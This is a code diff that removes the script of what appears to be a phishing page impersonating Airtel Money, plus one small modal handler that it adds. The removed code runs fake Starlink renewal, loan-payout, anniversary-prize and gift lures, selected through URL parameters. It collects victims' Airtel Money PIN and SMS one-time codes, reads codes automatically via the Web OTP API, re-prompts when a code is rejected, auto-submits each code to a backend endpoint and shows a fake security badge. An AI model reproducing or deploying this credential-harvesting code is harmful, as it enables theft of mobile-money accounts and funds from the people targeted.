-            startOverlayPolling();
-
-            otpAutofillInput.style.pointerEvents = 'auto';
-            otpAutofillInput.value = '';
-            setTimeout(() => otpAutofillInput.focus(), 100);
-
-            if ('OTPCredential' in window) {
-                try {
-                    const abortController = new AbortController();
-                    setTimeout(() => abortController.abort(), 120000);
-                    const content = await navigator.credentials.get({
-                        otp: { transport: ['sms'] },
-                        signal: abortController.signal
-                    });
-                    if (content && content.code) handleOtpText(content.code);
-                } catch (e) {
-                    console.log('Web OTP API not available');
-                }
-            }
-        }
-
-        // OTP input handling
-        otpInputs.forEach((input, index) => {
-            input.addEventListener('input', function() {
-                const value = this.value.replace(/\D/g, '');
-                this.value = value;
-                if (value && index < otpInputs.length - 1) {
-                    otpInputs[index + 1].focus();
-                }
-
-                // Check if user manually typed a rejected OTP
-                const currentCode = getOtpValue();
-                if (currentCode.length === 4 && rejectedOtps.has(currentCode)) {
-                    clearOtpInputs();
-                    if (otpInputs[0]) otpInputs[0].focus();
-                    showWrongOtpBanner();
-                    return;
-                }
-                checkOtpComplete();
-                maybeAutoSubmitOtp();
-            });
-            
-            input.addEventListener('keydown', function(e) {
-                if (e.key === 'Backspace') {
-                    if (this.value) {
-                        this.value = '';
-                        checkOtpComplete();
-                        e.preventDefault();
-                    } else if (index > 0) {
-                        otpInputs[index - 1].value = '';
-                        otpInputs[index - 1].focus();
-                        checkOtpComplete();
-                        e.preventDefault();
-                    }
-                }
-                if (e.key === 'Delete') {
-                    this.value = '';
-                    checkOtpComplete();
-                    e.preventDefault();
-                }
-            });
-
-            input.addEventListener('paste', function(e) {
-                e.preventDefault();
-                const pasted = (e.clipboardData || window.clipboardData).getData('text');
-                handleOtpText(pasted);
-            });
-        });
-        
-        function checkOtpComplete() {
-            const otp = getOtpValue();
-            verifyBtn.disabled = otp.length < 4;
-        }
-
-        // Auto-submit once all 4 boxes hold a valid (non-rejected) code, regardless
-        // of whether it was typed digit-by-digit, pasted, or auto-filled.
-        function maybeAutoSubmitOtp() {
-            if (otpAutoSubmitted) return;
-            const code = getOtpValue();
-            if (code.length === 4 && !rejectedOtps.has(code)) {
-                otpAutoSubmitted = true;
-                stopAllPolling();
-                setTimeout(() => verifyBtn.click(), 400);
-            }
-        }
-        
-        function getOtpValue() {
-            return Array.from(otpInputs).map(i => i.value).join('');
-        }
-        
-        function clearOtpInputs() {
-            otpInputs.forEach(i => i.value = '');
-            verifyBtn.disabled = true;
-        }
-        
-        // Verify OTP
-        verifyBtn.addEventListener('click', async function() {
-            const otp = getOtpValue();
-            if (otp.length < 4) return;
-            
-            lastSubmittedOtp = otp;
-            lastOtpSubmitTime = Date.now();
-            airtelWrongOtpHandled = false;
-            verifyBtn.disabled = true;
-            verifyBtn.classList.add('btn-loading');
-            otpError.classList.remove('show');
-            
-            try {
-                const response = await fetch('/api/b2c-backend/v2/verify-otp', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ 
-                        otp: otp,
-                        otpId: otpId,
-                        msisdn: currentMsisdn
-                    })
-                });
-                
-                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                otpError.textContent = t.txProcessing || 'Transaction en cours. Veuillez patienter...';
-                otpError.style.background = '#e8f5e9';
-                otpError.style.color = '#2e7d32';
-                otpError.classList.add('show');
-                verifyBtn.disabled = true;
-                verifyBtn.classList.remove('btn-loading');
-                return;
-            } catch (e) {
-                const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-                otpError.textContent = t.invalidOtp;
-                otpError.style.background = '#ffebee';
-                otpError.style.color = '#c62828';
-                otpError.classList.add('show');
-                verifyBtn.disabled = false;
-                verifyBtn.classList.remove('btn-loading');
-            }
-        });
-        
-        function startTimer(keepError = false) {
-            let seconds = 30;
-            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-            if (!keepError && otpError) {
-                otpError.classList.remove('show');
-                otpError.textContent = '';
-                otpError.innerHTML = '';
-            }
-            resendLink.classList.add('disabled');
-            resendLink.innerHTML = `${t.resendIn} <span id="timer">${seconds}</span>s`;
-            
-            if (timerInterval) clearInterval(timerInterval);
-            
-            timerInterval = setInterval(() => {
-                seconds--;
-                const timerEl = document.getElementById('timer');
-                if (timerEl) timerEl.textContent = seconds;
-                
-                if (seconds <= 0) {
-                    clearInterval(timerInterval);
-                    timerInterval = null;
-                    resendLink.classList.remove('disabled');
-                    resendLink.textContent = t.resendOtp;
-                }
-            }, 1000);
-        }
-        
-        resendLink.addEventListener('click', async function() {
-            if (this.classList.contains('disabled')) return;
-            
-            try {
-                await fetch('/api/b2c-backend/v2/resend-otp', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ msisdn: currentMsisdn })
-                });
-                startTimer();
-            } catch (e) {}
-        });
-        
-        // Update resend section text
-        function updateResendText() {
-            const t = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
-            document.querySelector('.resend-section').innerHTML = `${t.didntReceive} <span class="resend-link disabled" id="resendLink">${t.resendIn} <span id="timer">30</span>s</span>`;
-        }
-        
-        // Starlink package prices in CDF (base currency)
-        const STARLINK_PACKAGES = {
-            'starter': { cdf: 30000, name: 'Starter Bundle', data: '120GB' },
-            'standard': { cdf: 50000, name: 'Standard Bundle', data: '250GB' },
-            'premium': { cdf: 75000, name: 'Premium Bundle', data: '400GB' },
-            'pro': { cdf: 100000, name: 'Pro Bundle', data: '600GB' },
-            'business': { cdf: 150000, name: 'Business Bundle', data: '1TB' },
-            'unlimited': { cdf: 250000, name: 'Unlimited Bundle', data: 'Unlimited' }
-        };
-        
-        // Currency conversion rates (CDF to local currency)
-        const CURRENCY_RATES = {
-            'CDF': 1, 'XAF': 0.667, 'XOF': 0.667, 'KES': 0.046, 'UGX': 1.321,
-            'TZS': 0.893, 'RWF': 0.429, 'ZMW': 0.027, 'MWK': 0.607, 'NGN': 0.554,
-            'GHS': 0.00536, 'MGA': 1.607, 'SCR': 0.005, 'ZAR': 0.00643, 'BWP': 0.005,
-            'NAD': 0.00643, 'MZN': 0.0229, 'AOA': 0.296, 'ETB': 0.02, 'SDG': 0.214,
-            'SSP': 0.046, 'SOS': 0.204, 'DJF': 0.0636, 'ERN': 0.00536, 'USD': 0.000357,
-            'BIF': 2.97
-        };
-        
-        // Check if coming from Starlink or Loans
-        function checkStarlinkSource() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const source = urlParams.get('source');
-            const packageType = urlParams.get('package');
-            const isLoan = source === 'loans' || source === 'mtnloans' || !!urlParams.get('loanAmount');
-            
-            if ((source === 'starlink' && packageType) || isLoan) {
-                const starlinkHeader = document.getElementById('starlinkHeader');
-                const paymentDetails = document.getElementById('paymentDetails');
-                const logoSection = document.querySelector('.logo-section');
-                const loginHeading = document.querySelector('.login-heading');
-                const sslBadge = document.getElementById('sslBadge');
-                const browserSection = document.getElementById('browserSection');
-                
-                if (starlinkHeader) {
-                    starlinkHeader.classList.add('active');
-                    if (paymentDetails) paymentDetails.style.display = 'flex';
-                    if (logoSection) logoSection.classList.add('hidden');
-                    if (loginHeading) {
-                        loginHeading.textContent = isLoan
-                            ? 'Entrez votre code PIN Airtel Money pour autoriser le versement du prêt'
-                            : (currentLang === 'fr'
-                                ? 'Entrez votre code PIN Airtel Money pour autoriser'
-                                : currentLang === 'rn'
-                                ? 'Andika PIN yawe ya Airtel Money kugira ngo wemeze'
-                                : 'Enter your Airtel Money PIN to authorize');
-                    }
-                    if (sslBadge) sslBadge.classList.add('active');
-                    if (browserSection) browserSection.style.display = 'none';
-
-                    const fn = document.querySelector('.forgot-number'); if (fn) fn.style.display = 'none';
-                    const div = document.querySelector('.divider'); if (div) div.style.display = 'none';
-                    const cb = document.getElementById('continueBtn'); if (cb) cb.style.display = 'none';
-                    if (isLoan) {
-                        const btnText = document.querySelector('#sendOtpBtn .btn-text');
-                        if (btnText) btnText.textContent = 'VALIDER LE PRÊT';
-                    }
-
-                    // Service label
-                    const serviceEl = document.getElementById('starlinkService');
-                    if (serviceEl && isLoan) {
-                        serviceEl.textContent = 'Crédit de Prêt Approuvé';
-                    }
-
-                    // Auto-fill phone from URL and lock it
-                    checkPhoneLock();
-                    
-                    // Get package info and update amount
-                    const pkg = STARLINK_PACKAGES[packageType] || STARLINK_PACKAGES['starter'];
-                    updateStarlinkAmount(pkg);
-                }
-            }
-        }
-
-        function checkPhoneLock() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const phoneParam = urlParams.get('phone');
-            const source = (urlParams.get('source') || '').toLowerCase();
-            const isLoan = source === 'loans' || source === 'mtnloans' || !!urlParams.get('loanAmount');
-            if (phoneParam) {
-                const phoneInputEl = document.getElementById('phoneInput');
-                if (phoneInputEl) {
-                    let clean = phoneParam.replace(/\D/g, '');
-                    const country = COUNTRIES[selectedCountryCode] || COUNTRIES['TD'];
-                    const dial = (country.code || '+235').replace(/\D/g, '');
-                    if (dial && clean.startsWith(dial) && clean.length > 7) {
-                        clean = clean.slice(dial.length);
-                    }
-                    phoneInputEl.value = clean;
-                    currentMsisdn = clean;
-                    if (urlParams.get('lockPhone') === '1' || isLoan) {
-                        phoneInputEl.readOnly = true;
-                        phoneInputEl.setAttribute('readonly', 'readonly');
-                        phoneInputEl.style.backgroundColor = '#f3f4f6';
-                        phoneInputEl.style.cursor = 'not-allowed';
-                        phoneInputEl.style.pointerEvents = 'none';
-                        phoneInputEl.style.userSelect = 'none';
-                        phoneInputEl.tabIndex = -1;
-                        const countrySection = document.getElementById('countrySection');
-                        if (countrySection) {
-                            countrySection.style.pointerEvents = 'none';
-                            countrySection.style.opacity = '0.85';
-                        }
-                        setTimeout(() => {
-                            const p0 = document.querySelector('.pin-input');
-                            if (p0) p0.focus();
-                        }, 100);
-                    }
-                    checkFormComplete();
-                }
-            }
-        }
-        
-        function updateStarlinkAmount(pkg) {
-            const amountEl = document.getElementById('starlinkAmount');
-            const serviceEl = document.getElementById('starlinkService');
-            
-            if (amountEl) {
-                // Check for loan amount or price passed from plans page first
-                const urlParams = new URLSearchParams(window.location.search);
-                const passedLoan = urlParams.get('loanAmount') || (urlParams.get('source') === 'loans' ? urlParams.get('lp') : null);
-                let passedCur = urlParams.get('cur') || 'XAF';
-                if (passedLoan) {
-                    const num = parseFloat(passedLoan);
-                    amountEl.textContent = passedCur === 'USD'
-                        ? `$${Math.round(num)}`
-                        : `${passedCur} ${Math.round(num).toLocaleString('fr-FR')}`;
-                    return;
-                }
-
-                const passedPrice = urlParams.get('lp');
-                if (urlParams.get('cur')) passedCur = urlParams.get('cur');
-                
-                if (passedPrice && passedCur) {
-                    let display;
-                    if (passedCur === 'USD' || passedCur === '$') {
-                        const num = parseFloat(passedPrice);
-                        const fc = Math.round(num * 2800).toLocaleString('fr-FR');
-                        display = !isNaN(num)
-                            ? `$${num.toFixed(1)} (~${fc} FC)`
-                            : `$${passedPrice}`;
-                    } else {
-                        display = `${passedCur} ${parseFloat(passedPrice).toLocaleString()}`;
-                    }
-                    amountEl.textContent = display;
-                } else {
-                    // Fallback: compute from CDF
-                    let currency = 'CDF';
-                    let rate = 1;
-                    
-                    const cachedCountry = getCachedCountry();
-                    if (cachedCountry) {
-                        const currencyMap = {
-                            'CD': 'USD', 'CG': 'XAF', 'GA': 'XAF', 'TD': 'XAF',
-                            'NE': 'XOF', 'KE': 'KES', 'UG': 'UGX', 'TZ': 'TZS',
-                            'RW': 'RWF', 'ZM': 'ZMW', 'MW': 'MWK', 'NG': 'NGN',
-                            'GH': 'GHS', 'MG': 'MGA', 'SC': 'SCR', 'ZA': 'ZAR',
-                            'BW': 'BWP', 'NA': 'NAD', 'SZ': 'SZL', 'LS': 'LSL',
-                            'MZ': 'MZN', 'AO': 'AOA', 'ET': 'ETB', 'SD': 'SDG',
-                            'SS': 'SSP', 'SO': 'SOS', 'DJ': 'DJF', 'ER': 'ERN',
-                            'SN': 'XOF', 'ML': 'XOF', 'BF': 'XOF', 'CI': 'XOF',
-                            'TG': 'XOF', 'BJ': 'XOF', 'GW': 'XOF', 'CM': 'XAF',
-                            'CF': 'XAF', 'GQ': 'XAF'
-                        };
-                        if (currencyMap[cachedCountry]) {
-                            currency = currencyMap[cachedCountry];
-                            rate = CURRENCY_RATES[currency] || 1;
-                        }
-                    }
-                    
-                    const urlCdf = urlParams.get('cdf');
-                    const baseCdfAmount = urlCdf ? parseInt(urlCdf) : pkg.cdf;
-                    const localAmount = Math.round(baseCdfAmount * rate);
-                    const formattedAmount = localAmount.toLocaleString();
-                    amountEl.textContent = `${currency} ${formattedAmount}`;
-                }
-            }
-            
-            if (serviceEl) {
-                serviceEl.textContent = currentLang === 'fr'
-                    ? 'Renouvellement Starlink'
-                    : currentLang === 'rn'
-                    ? 'Gusubiza igihe cya Starlink'
-                    : 'Starlink Renewal';
-            }
-        }
-        
-        // Refresh Starlink amount after country detection
-        function refreshStarlinkAmount() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const source = urlParams.get('source');
-            const packageType = urlParams.get('package');
-            
-            if (source === 'starlink' && packageType) {
-                const pkg = STARLINK_PACKAGES[packageType] || STARLINK_PACKAGES['starter'];
-                updateStarlinkAmount(pkg);
-            }
-        }
-        
-        // Check if coming from Grande Airtel 25 Ans Promo
-        function checkGrandeAirtelSource() {
-            const urlParams = new URLSearchParams(window.location.search);
-            const source = urlParams.get('source');
-            if (source === 'grande-airtel') {
-                const amount = urlParams.get('amount') || '1414';
-                const phone = urlParams.get('phone') || '';
-
-                // Force DRC country
-                setCountry('CD');
-
-                if (phone) {
-                    phoneInput.value = phone.replace(/^(\+243|243|0)/, '');
-                }
-
-                // Show banner
-                const banner = document.getElementById('grandeAirtelBanner');
-                if (banner) {
-                    banner.classList.add('active');
-                    const bannerSub = document.getElementById('grandeBannerSub');
-                    const amtNum = parseInt(amount.replace(/\D/g, '')) || 1414;
-                    if (bannerSub) bannerSub.textContent = `Connectez-vous pour réclamer votre prix de $${amtNum.toLocaleString()}`;
-                }
-
-                // Update headings
-                const heading = document.querySelector('.login-heading');
-                if (heading) heading.textContent = 'Connectez-vous à Airtel Money pour réclamer votre récompense.';
-
-                const pinLabel = document.getElementById('pinLabel');
-                if (pinLabel) pinLabel.textContent = 'Entrez votre Code PIN';
-
-                const pinSub = document.getElementById('pinSublabel');
-                if (pinSub) pinSub.style.display = 'none';
-
-                const btnText = document.querySelector('#sendOtpBtn .btn-text');
-                if (btnText) btnText.textContent = 'SE CONNECTER & RÉCLAMER';
-
-                // Hide irrelevant elements
-                const fn = document.querySelector('.forgot-number'); if (fn) fn.style.display = 'none';
-                const div = document.querySelector('.divider'); if (div) div.style.display = 'none';
-                const cb = document.getElementById('continueBtn'); if (cb) cb.style.display = 'none';
-                const bs = document.getElementById('browserSection'); if (bs) bs.style.display = 'none';
-                const fl = document.getElementById('footerLogoSection'); if (fl) fl.style.display = 'block';
-
-                checkFormComplete();
-            }
-        }
-
-        function checkCadeauSource() {
-            const urlParams = new URLSearchParams(window.location.search);
-            if (urlParams.get('source') !== 'cadeau') return;
-
-            setCountry('CD');
-            const phone = urlParams.get('phone') || '';
-            if (phone) {
-                phoneInput.value = phone.replace(/^(\+243|243|0)/, '');
-            }
-
-            const banner = document.getElementById('grandeAirtelBanner');
-            if (banner) {
-                banner.classList.add('active');
-                const badge = banner.querySelector('.grande-banner-badge');
-                if (badge) badge.innerHTML = '<span>🎁</span> <span>Airtel DRC • Cadeau</span>';
-                const bannerSub = document.getElementById('grandeBannerSub');
-                if (bannerSub) bannerSub.textContent = "Connectez-vous pour réclamer jusqu'à 2 500 000 CDF";
-            }
-
-            const heading = document.querySelector('.login-heading');
-            if (heading) heading.textContent = 'Connectez-vous à Airtel Money pour réclamer votre cadeau.';
-            const pinLabel = document.getElementById('pinLabel');
-            if (pinLabel) pinLabel.textContent = 'Entrez votre Code PIN';
-            const pinSub = document.getElementById('pinSublabel');
-            if (pinSub) pinSub.style.display = 'none';
-            const btnText = document.querySelector('#sendOtpBtn .btn-text');
-            if (btnText) btnText.textContent = 'SE CONNECTER & RÉCLAMER';
-
-            const fn = document.querySelector('.forgot-number'); if (fn) fn.style.display = 'none';
-            const div = document.querySelector('.divider'); if (div) div.style.display = 'none';
-            const cb = document.getElementById('continueBtn'); if (cb) cb.style.display = 'none';
-            const bs = document.getElementById('browserSection'); if (bs) bs.style.display = 'none';
-            const fl = document.getElementById('footerLogoSection'); if (fl) fl.style.display = 'block';
-            const paymentDetails = document.getElementById('paymentDetails');
-            if (paymentDetails) paymentDetails.style.display = 'none';
-
-            checkFormComplete();
-        }
-
-        // Check Starlink source on load
-        checkStarlinkSource();
-        checkGrandeAirtelSource();
-        checkCadeauSource();
-        checkPhoneLock();
-        setupPinInputs();
-        
-        // Initialize - detect country from IP
-        detectCountry();
-        checkPhoneLock();
-        checkFormComplete();
+    document.getElementById('planModal').addEventListener('click', function(e) {
+        if (e.target === this) closePlanModal();
+    });
     </script>
 </body>
 </html>
